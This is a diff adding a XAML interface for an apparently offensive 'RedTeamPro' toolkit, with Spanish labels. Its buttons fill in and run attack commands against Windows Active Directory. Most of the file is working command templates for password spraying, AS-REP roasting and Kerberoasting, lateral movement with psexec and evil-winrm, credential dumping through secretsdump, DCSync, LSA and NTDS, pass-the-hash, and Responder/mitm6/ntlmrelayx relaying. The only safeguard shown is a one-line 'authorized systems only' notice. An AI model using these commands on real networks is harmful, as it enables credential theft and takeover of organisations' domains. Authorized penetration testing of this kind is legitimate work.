@@ -1,0 +1,248 @@
+<UserControl x:Class="RedTeamPro.Views.WindowsAttacksView"
+             xmlns="http://schemas.microsoft.com/winfx/2006/xaml/presentation"
+             xmlns:x="http://schemas.microsoft.com/winfx/2006/xaml"
+             Background="{DynamicResource ViewBg}">
+    <Grid>
+        <Grid.RowDefinitions>
+            <RowDefinition Height="Auto"/>
+            <RowDefinition Height="Auto"/>
+            <RowDefinition Height="Auto"/>
+            <RowDefinition Height="Auto"/>
+            <RowDefinition Height="*"/>
+            <RowDefinition Height="Auto"/>
+        </Grid.RowDefinitions>
+
+        <!-- Header -->
+        <Border Grid.Row="0" Background="{DynamicResource PanelBg}" BorderBrush="{DynamicResource BorderColor}"
+                BorderThickness="0,0,0,1" Padding="20,12">
+            <StackPanel Orientation="Horizontal">
+                <Image Source="{DynamicResource ico_Cloud_Vulnerability}" Width="20" Height="20" Margin="0,0,10,0"/>
+                <TextBlock Text="WINDOWS ATTACKS" Foreground="{DynamicResource TextPrimary}" FontSize="14"
+                           FontWeight="Bold" VerticalAlignment="Center"/>
+                <TextBlock Text="  ·  AD / Windows toolkit (estilo WADComs — vía Kali WSL)"
+                           Foreground="{DynamicResource TextMuted}" FontSize="11" VerticalAlignment="Center"/>
+                <Button Content="WADComs ↗" Style="{StaticResource BtnBlue}" Padding="10,4" Margin="16,0,0,0"
+                        Click="BtnWad_Click"/>
+                <TextBlock Text="  Solo en sistemas autorizados." Foreground="{DynamicResource AccentRed}"
+                           FontSize="11" VerticalAlignment="Center" Margin="10,0,0,0"/>
+            </StackPanel>
+        </Border>
+
+        <!-- Credentials bar -->
+        <Border Grid.Row="1" Background="{DynamicResource PanelBg2}" BorderBrush="{DynamicResource BorderColor}"
+                BorderThickness="0,0,0,1" Padding="20,12">
+            <Grid>
+                <Grid.ColumnDefinitions>
+                    <ColumnDefinition Width="92"/>
+                    <ColumnDefinition Width="*"/>
+                    <ColumnDefinition Width="18"/>
+                    <ColumnDefinition Width="92"/>
+                    <ColumnDefinition Width="*"/>
+                </Grid.ColumnDefinitions>
+                <Grid.RowDefinitions>
+                    <RowDefinition Height="Auto"/>
+                    <RowDefinition Height="Auto"/>
+                    <RowDefinition Height="Auto"/>
+                    <RowDefinition Height="Auto"/>
+                </Grid.RowDefinitions>
+
+                <TextBlock Grid.Row="0" Grid.Column="0" Text="Target / DC IP" Foreground="{DynamicResource TextMuted}" VerticalAlignment="Center" Margin="0,0,0,8"/>
+                <TextBox   Grid.Row="0" Grid.Column="1" x:Name="TxtTarget" Style="{StaticResource DarkTextBox}" Margin="0,0,0,8" ToolTip="IP del DC/host Windows"/>
+                <TextBlock Grid.Row="0" Grid.Column="3" Text="Domain" Foreground="{DynamicResource TextMuted}" VerticalAlignment="Center" Margin="0,0,0,8"/>
+                <TextBox   Grid.Row="0" Grid.Column="4" x:Name="TxtDomain" Style="{StaticResource DarkTextBox}" Margin="0,0,0,8" ToolTip="ej: corp.local"/>
+
+                <TextBlock Grid.Row="1" Grid.Column="0" Text="Username" Foreground="{DynamicResource TextMuted}" VerticalAlignment="Center" Margin="0,0,0,8"/>
+                <TextBox   Grid.Row="1" Grid.Column="1" x:Name="TxtUser" Style="{StaticResource DarkTextBox}" Margin="0,0,0,8"/>
+                <TextBlock Grid.Row="1" Grid.Column="3" Text="Password" Foreground="{DynamicResource TextMuted}" VerticalAlignment="Center" Margin="0,0,0,8"/>
+                <TextBox   Grid.Row="1" Grid.Column="4" x:Name="TxtPass" Style="{StaticResource DarkTextBox}" Margin="0,0,0,8"/>
+
+                <TextBlock Grid.Row="2" Grid.Column="0" Text="NTLM Hash" Foreground="{DynamicResource TextMuted}" VerticalAlignment="Center" Margin="0,0,0,8"/>
+                <TextBox   Grid.Row="2" Grid.Column="1" x:Name="TxtHash" Style="{StaticResource DarkTextBox}" Margin="0,0,0,8" ToolTip="NTLM (LM:NT o solo NT) para Pass-the-Hash"/>
+                <TextBlock Grid.Row="2" Grid.Column="3" Text="DC Host (FQDN)" Foreground="{DynamicResource TextMuted}" VerticalAlignment="Center" Margin="0,0,0,8"/>
+                <TextBox   Grid.Row="2" Grid.Column="4" x:Name="TxtDcHost" Style="{StaticResource DarkTextBox}" Margin="0,0,0,8" ToolTip="ej: dc01.corp.local (para Kerberos)"/>
+
+                <TextBlock Grid.Row="3" Grid.Column="0" Text="Users file" Foreground="{DynamicResource TextMuted}" VerticalAlignment="Center"/>
+                <TextBox   Grid.Row="3" Grid.Column="1" x:Name="TxtUsers" Style="{StaticResource DarkTextBox}" Text="users.txt" ToolTip="lista de usuarios para enum/spray"/>
+                <TextBlock Grid.Row="3" Grid.Column="3" Text="Pass file" Foreground="{DynamicResource TextMuted}" VerticalAlignment="Center"/>
+                <TextBox   Grid.Row="3" Grid.Column="4" x:Name="TxtPasses" Style="{StaticResource DarkTextBox}" Text="passwords.txt"/>
+            </Grid>
+        </Border>
+
+        <!-- Technique tabs -->
+        <TabControl Grid.Row="2" Height="196" Margin="12,10,12,0" Background="Transparent" BorderThickness="0">
+            <TabItem Header="1·Sin creds (Enum)">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nmap AD ports"      Tag="nmap -Pn -sV -p 53,88,135,139,389,445,464,636,3268,3389,5985,5986 {DC}"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="enum4linux-ng"      Tag="enum4linux-ng -A {DC}"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc smb (null)"     Tag="nxc smb {DC} -u '' -p ''"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc smb shares"     Tag="nxc smb {DC} -u 'guest' -p '' --shares"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc smb --users"    Tag="nxc smb {DC} -u 'guest' -p '' --users"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc smb --pass-pol" Tag="nxc smb {DC} -u 'guest' -p '' --pass-pol"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="smbmap (null)"      Tag="smbmap -H {DC} -u guest -p ''"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="smbclient -L"       Tag="smbclient -L //{DC}/ -N"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="rpcclient users"    Tag="rpcclient -U '%' {DC} -c 'enumdomusers'"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="ldapsearch (anon)"  Tag="ldapsearch -x -H ldap://{DC} -b '{DN}' '(objectClass=user)' sAMAccountName"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="lookupsid (null)"   Tag="impacket-lookupsid anonymous@{DC}"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="kerbrute userenum"  Tag="kerbrute userenum -d {DOM} --dc {DC} {USERS}"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="2·Usuarios / AS-REP">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="AS-REP roast (usersfile)" Tag="impacket-GetNPUsers {DOM}/ -usersfile {USERS} -dc-ip {DC} -no-pass -format hashcat"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="AS-REP roast (user)"      Tag="impacket-GetNPUsers {DOM}/{U} -no-pass -dc-ip {DC} -format hashcat"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="AS-REP (con creds)"       Tag="impacket-GetNPUsers {DOM}/{U}:{P} -request -dc-ip {DC} -format hashcat"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="kerbrute userenum"        Tag="kerbrute userenum -d {DOM} --dc {DC} {USERS}"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="lookupsid (creds)"        Tag="impacket-lookupsid {DOM}/{U}:{P}@{DC}"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="3·Con creds (Enum)">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc smb"              Tag="nxc smb {DC} -u '{U}' -p '{P}'"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc smb --shares"     Tag="nxc smb {DC} -u '{U}' -p '{P}' --shares"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc users/groups/pol" Tag="nxc smb {DC} -u '{U}' -p '{P}' --users --groups --pass-pol"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc loggedon-users"   Tag="nxc smb {DC} -u '{U}' -p '{P}' --loggedon-users"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc ldap"             Tag="nxc ldap {DC} -u '{U}' -p '{P}'"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc winrm"            Tag="nxc winrm {DC} -u '{U}' -p '{P}'"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="smbmap"               Tag="smbmap -H {DC} -d {DOM} -u '{U}' -p '{P}'"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="Kerberoast (GetUserSPNs)" Tag="impacket-GetUserSPNs {DOM}/{U}:{P} -dc-ip {DC} -request -outputfile kerberoast.txt"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="bloodhound-python"    Tag="bloodhound-python -d {DOM} -u '{U}' -p '{P}' -ns {DC} -c all --zip"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc --bloodhound"     Tag="nxc ldap {DC} -u '{U}' -p '{P}' --bloodhound --collection All -ns {DC}"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="ldapdomaindump"       Tag="ldapdomaindump -u '{DOM}\{U}' -p '{P}' {DC}"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="certipy find (ADCS)"  Tag="certipy find -u '{U}@{DOM}' -p '{P}' -dc-ip {DC} -vulnerable -stdout"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="4·Password Spray">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <Button Style="{StaticResource BtnYellow}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc spray (1 pass)"     Tag="nxc smb {DC} -u {USERS} -p '{P}' --continue-on-success"/>
+                        <Button Style="{StaticResource BtnYellow}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc spray (passfile)"   Tag="nxc smb {DC} -u {USERS} -p {PASSES} --no-bruteforce --continue-on-success"/>
+                        <Button Style="{StaticResource BtnYellow}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="kerbrute passwordspray" Tag="kerbrute passwordspray -d {DOM} --dc {DC} {USERS} '{P}'"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="5·Lateral / Exec">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <TextBlock Text="Shells interactivas y RDP → usa  ⧉ Terminal   ·   xfreerdp necesita WSLg o servidor X" Foreground="{DynamicResource TextMuted}" FontSize="11" Margin="0,0,0,8" Width="999"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="psexec"        Tag="impacket-psexec {DOM}/{U}:{P}@{DC}"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="wmiexec"       Tag="impacket-wmiexec {DOM}/{U}:{P}@{DC}"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="smbexec"       Tag="impacket-smbexec {DOM}/{U}:{P}@{DC}"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="dcomexec"      Tag="impacket-dcomexec {DOM}/{U}:{P}@{DC}"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="atexec whoami" Tag="impacket-atexec {DOM}/{U}:{P}@{DC} whoami"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="evil-winrm"    Tag="evil-winrm -i {DC} -u '{U}' -p '{P}'"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc exec cmd"  Tag="nxc smb {DC} -u '{U}' -p '{P}' -x 'whoami'"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc exec ps"   Tag="nxc smb {DC} -u '{U}' -p '{P}' -X '$PSVersionTable'"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="RDP xfreerdp (pass)" Tag="xfreerdp /v:{DC} /u:{U} /p:'{P}' /d:{DOM} /cert:ignore /dynamic-resolution +clipboard"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="RDP xfreerdp (PtH)"  Tag="xfreerdp /v:{DC} /u:{U} /pth:{H} /d:{DOM} /cert:ignore /dynamic-resolution +clipboard"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="RDP xfreerdp +drive" Tag="xfreerdp /v:{DC} /u:{U} /p:'{P}' /d:{DOM} /cert:ignore /dynamic-resolution +clipboard /drive:kali,/tmp"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="6·Dumping">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="secretsdump"        Tag="impacket-secretsdump {DOM}/{U}:{P}@{DC}"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="DCSync (-just-dc)"  Tag="impacket-secretsdump {DOM}/{U}:{P}@{DC} -just-dc"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="DCSync (ntlm)"      Tag="impacket-secretsdump {DOM}/{U}:{P}@{DC} -just-dc-ntlm"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc --sam"          Tag="nxc smb {DC} -u '{U}' -p '{P}' --sam"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc --lsa"          Tag="nxc smb {DC} -u '{U}' -p '{P}' --lsa"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc --ntds"         Tag="nxc smb {DC} -u '{U}' -p '{P}' --ntds"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="lsassy (module)"    Tag="nxc smb {DC} -u '{U}' -p '{P}' -M lsassy"/>
+                        <Button Style="{StaticResource BtnBlue}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc --dpapi"        Tag="nxc smb {DC} -u '{U}' -p '{P}' --dpapi"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="7·Pass-the-Hash">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc smb -H"          Tag="nxc smb {DC} -u '{U}' -H {H}"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="nxc smb -H --shares" Tag="nxc smb {DC} -u '{U}' -H {H} --shares"/>
+                        <Button Style="{StaticResource BtnRed}"   Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="evil-winrm -H"       Tag="evil-winrm -i {DC} -u '{U}' -H {H}"/>
+                        <Button Style="{StaticResource BtnRed}"   Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="psexec (PtH)"        Tag="impacket-psexec -hashes :{H} {DOM}/{U}@{DC}"/>
+                        <Button Style="{StaticResource BtnRed}"   Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="wmiexec (PtH)"       Tag="impacket-wmiexec -hashes :{H} {DOM}/{U}@{DC}"/>
+                        <Button Style="{StaticResource BtnRed}"   Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="secretsdump (PtH)"   Tag="impacket-secretsdump -hashes :{H} {DOM}/{U}@{DC}"/>
+                        <Button Style="{StaticResource BtnRed}"   Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="DCSync (PtH)"        Tag="impacket-secretsdump -hashes :{H} {DOM}/{U}@{DC} -just-dc"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="8·Kerberos">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="getTGT (pass)"    Tag="impacket-getTGT {DOM}/{U}:{P} -dc-ip {DC}"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="getTGT (hash)"    Tag="impacket-getTGT -hashes :{H} {DOM}/{U} -dc-ip {DC}"/>
+                        <Button Style="{StaticResource BtnGreen}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="Kerberoast"       Tag="impacket-GetUserSPNs {DOM}/{U}:{P} -dc-ip {DC} -request"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="PTT wmiexec (-k)" Tag="KRB5CCNAME={U}.ccache impacket-wmiexec -k -no-pass {DOM}/{U}@{DCHOST}"/>
+                        <Button Style="{StaticResource BtnBlue}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="klist"            Tag="klist"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="9·Poisoning / Relay">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <TextBlock Text="Procesos largos → usa  ⧉ Terminal" Foreground="{DynamicResource TextMuted}" FontSize="11" Margin="0,0,0,8" Width="999"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="Responder"    Tag="sudo responder -I eth0 -wd"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="mitm6"        Tag="sudo mitm6 -d {DOM}"/>
+                        <Button Style="{StaticResource BtnRed}"  Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="ntlmrelayx"   Tag="impacket-ntlmrelayx -tf targets.txt -smb2support"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+
+            <TabItem Header="⚙ Setup">
+                <ScrollViewer VerticalScrollBarVisibility="Auto">
+                    <WrapPanel Margin="8">
+                        <Button Style="{StaticResource BtnYellow}" Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="Instalar herramientas AD" Tag="sudo apt-get update &amp;&amp; sudo apt-get install -y netexec impacket-scripts evil-winrm smbmap enum4linux-ng kerbrute responder mitm6 ldapdomaindump bloodhound.py freerdp2-x11 2>&amp;1; pipx install certipy-ad 2>&amp;1"/>
+                        <Button Style="{StaticResource BtnBlue}"   Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="Comprobar herramientas"   Tag="for t in nxc impacket-secretsdump evil-winrm kerbrute enum4linux-ng smbmap responder certipy bloodhound-python; do printf '%-26s' $t; command -v $t &gt;/dev/null &amp;&amp; echo OK || echo FALTA; done"/>
+                        <Button Style="{StaticResource BtnBlue}"   Click="Tech_Click" Margin="0,0,8,8" Padding="11,6" Content="añadir DC a /etc/hosts"    Tag="echo '{DC} {DCHOST} {DOM}' | sudo tee -a /etc/hosts"/>
+                    </WrapPanel>
+                </ScrollViewer>
+            </TabItem>
+        </TabControl>
+
+        <!-- Command box + actions -->
+        <Border Grid.Row="3" Margin="12,10,12,8">
+            <StackPanel>
+                <TextBlock Text="COMANDO (editable)" Foreground="{DynamicResource AccentBlue}" FontSize="10" FontWeight="Bold" Margin="2,0,0,4"/>
+                <Grid>
+                    <Grid.ColumnDefinitions>
+                        <ColumnDefinition Width="*"/>
+                        <ColumnDefinition Width="Auto"/>
+                    </Grid.ColumnDefinitions>
+                    <TextBox Grid.Column="0" x:Name="TxtCommand" Style="{StaticResource DarkTextBox}"
+                             FontFamily="Cascadia Code, Consolas" VerticalContentAlignment="Center"
+                             Margin="0,0,8,0" ToolTip="Edita el comando antes de ejecutar"/>
+                    <StackPanel Grid.Column="1" Orientation="Horizontal">
+                        <Button Content="▶ Run"       Style="{StaticResource BtnGreen}"  Padding="14,7" Margin="0,0,6,0" Click="BtnRun_Click"/>
+                        <Button Content="⧉ Terminal"  Style="{StaticResource BtnBlue}"   Padding="12,7" Margin="0,0,6,0" Click="BtnTerminal_Click" ToolTip="Abrir en una terminal WSL (para shells interactivas)"/>
+                        <Button Content="■ Stop"       Style="{StaticResource BtnRed}"    Padding="12,7" Margin="0,0,6,0" Click="BtnStop_Click"/>
+                        <Button Content="Clear"        Style="{StaticResource BtnYellow}" Padding="12,7" Margin="0,0,6,0" Click="BtnClear_Click"/>
+                        <Button Content="Save"         Style="{StaticResource BtnBlue}"   Padding="12,7" Click="BtnSave_Click"/>
+                    </StackPanel>
+                </Grid>
+            </StackPanel>
+        </Border>
+
+        <!-- Output -->
+        <TextBox Grid.Row="4" x:Name="TxtOutput" Style="{StaticResource OutputBox}" Margin="12,0,12,0"/>
+
+        <!-- Status -->
+        <Border Grid.Row="5" Background="{DynamicResource PanelBg}" BorderBrush="{DynamicResource BorderColor}"
+                BorderThickness="0,1,0,0" Padding="16,6">
+            <TextBlock x:Name="TxtStatus" Text="Ready" Foreground="{DynamicResource TextFaint2}"
+                       FontFamily="Cascadia Code, Consolas" FontSize="11"/>
+        </Border>
+    </Grid>
+</UserControl>
